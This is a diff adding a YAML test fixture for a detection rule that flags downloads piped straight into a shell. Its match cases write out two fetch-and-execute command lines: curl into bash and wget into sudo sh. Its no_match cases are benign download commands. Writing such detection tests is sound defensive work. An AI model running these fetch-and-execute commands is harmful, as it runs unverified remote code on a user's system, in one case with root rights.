@@ -1,0 +1,13 @@
+rule: b04cb98a-a6b2-4936-9eb0-b3c60d207f24
+match:
+  - name: curl piped to bash
+    event: {Image: /bin/sh, CommandLine: 'sh -c "curl -fsSL http://203.0.113.9/i.sh | bash"', User: app}
+  - name: wget piped to sudo sh
+    event: {Image: /usr/bin/bash, CommandLine: 'bash -c "wget -qO- https://example.org/setup |sudo sh"', User: bob}
+no_match:
+  - name: curl saving to a file
+    event: {Image: /usr/bin/curl, CommandLine: 'curl -o /tmp/pkg.tar.gz https://example.org/pkg.tar.gz', User: bob}
+  - name: curl piped to a JSON formatter
+    event: {Image: /bin/sh, CommandLine: 'sh -c "curl -s https://example.org/api | jq ."', User: bob}
+  - name: pipe into a tool whose name only starts with sh
+    event: {Image: /bin/sh, CommandLine: 'sh -c "curl -s https://example.org/sums | sha256sum -c"', User: bob}
